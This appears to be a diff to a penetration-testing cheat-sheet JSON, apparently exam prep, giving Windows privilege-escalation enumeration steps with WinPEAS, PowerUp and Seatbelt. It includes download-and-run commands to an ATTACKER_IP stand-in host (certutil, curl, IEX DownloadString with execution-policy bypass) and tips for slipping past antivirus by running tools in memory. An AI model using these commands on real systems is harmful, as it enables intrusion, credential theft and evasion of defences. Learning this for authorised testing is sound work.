@@ -16660,7 +16660,7 @@
   "id": "v3-sa-37",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Run WinPEAS / PowerUp / Seatbelt",
-  "description": "Automated enumeration for Windows. WinPEAS is the most comprehensive. Transfer it and run. Focus on colored/highlighted findings.",
+  "description": "Automated enumeration for Windows. WinPEAS is the most comprehensive. Everything stages in your own %TEMP% and every on-box line is cmd /c wrapped, so one copy-paste works in evil-winrm, a cmd rev shell and RDP. Focus on colored/highlighted findings.",
   "commands": [
    {
     "cmd": "",
@@ -16750,6 +16750,11 @@
   ],
   "alternatives": [
    {
+    "cmd": "cmd /c \"echo %TEMP%\"",
+    "explanation": "Your own Temp folder - always writable for the logged-in user. Note the real path: READ needs it for the evil-winrm download",
+    "section": "FOLDER"
+   },
+   {
     "cmd": "",
     "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "TRANSFER",
@@ -16767,29 +16772,22 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "On the box: winPEAS from the shared drive",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe\"",
+    "explanation": "RDP: winPEAS from the shared drive into your own Temp",
     "section": "TRANSFER",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %TEMP%\\wp.exe\"",
+    "explanation": "HTTP from Kali when the share is not there",
     "section": "TRANSFER",
     "route": "RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "TRANSFER",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %TEMP%\\wp.exe\"",
+    "explanation": "winPEAS over HTTP into %TEMP% - the one folder every logged-in user can write",
     "section": "TRANSFER",
     "route": [
      "cmd (rev shell)",
@@ -16797,154 +16795,121 @@
     ]
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/winPEASx64.exe -o C:\\Windows\\Temp\\wp.exe",
-    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/winPEASx64.exe -o %TEMP%\\wp.exe\"",
+    "explanation": "curl.exe ships with Windows 10 1803+ / Server 2019+",
     "section": "TRANSFER",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
-    "explanation": "The PowerShell form",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile %TEMP%\\wp.exe\"",
+    "explanation": "Invoke-WebRequest, launched from cmd so %TEMP% still expands",
     "section": "TRANSFER",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "curl is missing too (older than Windows 10)"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "cmd": "upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe",
+    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed. Path = what FOLDER printed, with forward slashes",
     "section": "TRANSFER",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ],
+    "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
+    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "TRANSFER"
+    "cmd": "cmd /c \"if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "winPEAS is there? MISSING right after a download that reported success = AV deleted it",
+    "section": "CHECK"
    },
    {
-    "cmd": "cmd /c \"echo hi > C:\\Windows\\Temp\\t.txt & if exist C:\\Windows\\Temp\\t.txt (echo WRITABLE) else (echo NOT WRITABLE)\"",
-    "explanation": "MISSING? First find out whether this user can write to C:\\Windows\\Temp at all (hardened boxes deny it)",
-    "section": "TRANSFER",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEAS.bat %TEMP%\\winPEAS.bat\"",
+    "explanation": "The batch version of winPEAS - rarely flagged, fewer checks",
+    "section": "CHECK",
     "fallback": true,
-    "useWhen": "the check says MISSING"
+    "useWhen": "MISSING after a successful download = AV. Try the .bat"
    },
    {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %USERPROFILE%\\Documents\\wp.exe\"",
-    "explanation": "NOT WRITABLE: use your own Documents folder for the download, the run and the output instead (%USERPROFILE% expands inside cmd /c from either shell)",
-    "section": "TRANSFER",
+    "cmd": "cmd /c \"%TEMP%\\winPEAS.bat > %TEMP%\\wp.txt 2>&1\"",
+    "explanation": "Run the .bat into the same wp.txt",
+    "section": "CHECK",
     "fallback": true,
-    "useWhen": "Temp is NOT WRITABLE"
+    "useWhen": "MISSING after a successful download = AV. Try the .bat"
    },
    {
-    "cmd": "cmd /c \"%USERPROFILE%\\Documents\\wp.exe > %USERPROFILE%\\Documents\\wp.txt 2>&1\"",
-    "explanation": "Run from Documents to a file there; read it with type %USERPROFILE%\\Documents\\wp.txt",
-    "section": "TRANSFER",
+    "cmd": "Invoke-Binary /home/mark/evil/winPEASx64.exe",
+    "explanation": "evil-winrm loads the exe from Kali and runs it in memory - nothing lands on disk for AV to eat",
+    "section": "CHECK",
+    "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "Temp is NOT WRITABLE"
-   },
-   {
-    "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
-    "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink",
-    "section": "RUN",
-    "route": [
-     "cmd (rev shell)",
-     "RDP"
-    ]
-   },
-   {
-    "cmd": "cmd /c \"C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1\"",
-    "section": "RUN",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ],
-    "explanation": "evil-winrm: run it to the file through cmd /c (a few minutes) - PowerShell would otherwise drop the colour escapes and stderr differently. start /b is cmd-only: in PowerShell start is Start-Process and rejects /b"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Fast mode skips the slow filesystem searches - the right first pass when you are time-boxed; rerun full later",
-    "section": "RUN",
-    "fallback": true,
-    "useWhen": "you are time-boxed - fast mode skips the slow filesystem searches"
+    "useWhen": "AV ate the file and you are on evil-winrm"
    },
    {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
-    "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
-    "note": "Fileless, so it often survives where the WinPEAS EXE is caught.",
-    "section": "RUN",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ],
+    "explanation": "Same, launched from cmd: powershell -ep bypass -c",
+    "section": "CHECK",
+    "route": "cmd (rev shell)",
     "fallback": true,
-    "useWhen": "winPEAS is caught by AV - PowerUp runs in memory"
+    "useWhen": "wp.exe MISSING / blocked by AV - run PowerUp in memory (no disk)"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\PowerUp.ps1 C:\\Windows\\Temp\\PowerUp.ps1",
-    "explanation": "On the box: PowerUp from the shared drive",
-    "section": "RUN",
-    "route": "RDP",
+    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks",
+    "explanation": "PowerUp in memory - nothing on disk, hits every service/autorun/unquoted-path check in one shot",
+    "section": "CHECK",
+    "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "winPEAS is caught by AV - PowerUp from the shared drive"
+    "useWhen": "wp.exe MISSING / blocked by AV - run PowerUp in memory (no disk)"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PowerUp.ps1 -OutFile C:\\Windows\\Temp\\PowerUp.ps1\"",
-    "explanation": "Pull it over HTTP instead",
+    "cmd": "cmd /c \"%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
+    "explanation": "Full run into wp.txt (5-10 min). The same line works in evil-winrm, a cmd shell and RDP",
+    "section": "RUN"
+   },
+   {
+    "cmd": "cmd /c \"start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
+    "explanation": "Background it so the rev shell prompt comes back; dir %TEMP%\\wp.txt to watch it grow",
     "section": "RUN",
-    "route": "RDP",
+    "route": "cmd (rev shell)",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "a cmd rev shell and you want the prompt back while it runs"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\PowerUp.ps1 (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "RUN",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"Import-Module C:\\Windows\\Temp\\PowerUp.ps1; Invoke-AllChecks\"",
-    "explanation": "PowerUp Invoke-AllChecks from the copied file - service misconfigs and autologon creds",
-    "section": "RUN",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
-    "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp",
+    "cmd": "cmd /c \"%TEMP%\\wp.exe fast > %TEMP%\\wp.txt 2>&1\"",
+    "explanation": "fast skips the slow filesystem searches",
     "section": "RUN",
     "fallback": true,
-    "useWhen": "PowerUp is caught too - PrivescCheck is another in-memory check"
+    "useWhen": "you are time-boxed"
    },
    {
-    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
-    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it",
+    "cmd": "cmd /c \"taskkill /F /IM wp.exe\"",
+    "explanation": "Kill it and read what it wrote so far",
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "hung >10 min"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable\\\" /c:\\\"password\\\" /c:\\\"cmdkey\\\"\"",
+    "explanation": "Quick grep for the leads on the box before pulling the file back",
     "section": "READ"
    },
    {
-    "cmd": "download C:/Windows/Temp/wp.txt wp.txt",
-    "explanation": "Inside evil-winrm: pull the capture back to Kali - forward slashes (evil-winrm strips backslashes). Saves to the folder you launched evil-winrm from. From a plain shell use the nc or smbserver route on the File Transfers card",
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt",
+    "explanation": "Path = what FOLDER printed, forward slashes (backslashes break evil-winrm). Lands in the folder you launched evil-winrm from",
     "section": "READ",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ]
+    "route": "PowerShell (evil-winrm)"
    },
    {
-    "cmd": "copy C:\\Windows\\Temp\\wp.txt \\\\tsclient\\evil\\",
+    "cmd": "cmd /c \"copy %TEMP%\\wp.txt \\\\tsclient\\evil\\wp.txt\"",
+    "explanation": "RDP: straight into ~/evil on Kali",
     "section": "READ",
-    "route": [
-     "RDP"
-    ],
-    "explanation": "RDP: the capture lands in ~/evil on Kali through the shared drive"
+    "route": "RDP"
    },
    {
     "cmd": "",
@@ -16959,81 +16924,111 @@
     "section": "READ"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "On the box: Seatbelt from the shared drive",
-    "section": "SEATBELT",
-    "route": "RDP"
+    "cmd": "",
+    "step": true,
+    "explanation": "Optional: Seatbelt is extra context - saved credentials, RDP/PuTTY sessions, token privileges winPEAS tends to miss. Expand the fallbacks below for the full transfer/run/read chain.",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "SEATBELT",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "RDP: Seatbelt from the shared drive into your own Temp",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "HTTP from Kali when the share is not there",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
     "route": "RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "SEATBELT",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "SEATBELT",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe %TEMP%\\sb.exe\"",
+    "explanation": "Seatbelt over HTTP into %TEMP% - the one folder every logged-in user can write",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
     "route": [
      "cmd (rev shell)",
      "PowerShell (evil-winrm)"
-    ]
+    ],
+    "fallback": true,
+    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/Seatbelt.exe -o C:\\Windows\\Temp\\sb.exe",
-    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
-    "section": "SEATBELT",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/Seatbelt.exe -o %TEMP%\\sb.exe\"",
+    "explanation": "curl.exe ships with Windows 10 1803+ / Server 2019+",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "SEATBELT",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile %TEMP%\\sb.exe\"",
+    "explanation": "Invoke-WebRequest, launched from cmd so %TEMP% still expands",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "curl is missing too (older than Windows 10)"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "section": "SEATBELT",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ],
+    "cmd": "upload /home/mark/evil/Seatbelt.exe C:/Users/<USER>/AppData/Local/Temp/sb.exe",
+    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed. Path = what FOLDER printed, with forward slashes",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
+    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "SEATBELT"
+    "cmd": "cmd /c \"if exist %TEMP%\\sb.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "Seatbelt is there? MISSING right after a download that reported success = AV deleted it",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "fallback": true,
+    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\sb.exe -group=user",
-    "explanation": "Your user's context: saved credentials, RDP/PuTTY sessions, interesting files, token privileges. Read it with the Seatbelt block on the reading card",
-    "section": "SEATBELT"
+    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1\"",
+    "explanation": "User-focused checks into sb.txt",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "fallback": true,
+    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
-    "explanation": "Every Seatbelt check - thorough but noisy",
-    "section": "SEATBELT",
+    "cmd": "cmd /c \"%TEMP%\\sb.exe -group=all > %TEMP%\\sb.txt 2>&1\"",
+    "explanation": "Every check",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
     "fallback": true,
     "useWhen": "-group=user found nothing and you want every check (thorough but noisy)"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\sb.txt\"",
+    "explanation": "Read the Seatbelt result",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "fallback": true,
+    "useWhen": "you want saved creds, RDP/PuTTY sessions and token details winPEAS missed"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sb.txt sb.txt",
+    "explanation": "Pull it back over evil-winrm (path from FOLDER, forward slashes)",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
+   },
+   {
+    "cmd": "cmd /c \"copy %TEMP%\\sb.txt \\\\tsclient\\evil\\sb.txt\"",
+    "explanation": "RDP: copy to ~/evil",
+    "section": "OPTIONAL - EXTRA CONTEXT (SAVED CREDS, SESSIONS)",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
    }
   ],
   "seeAlso": [
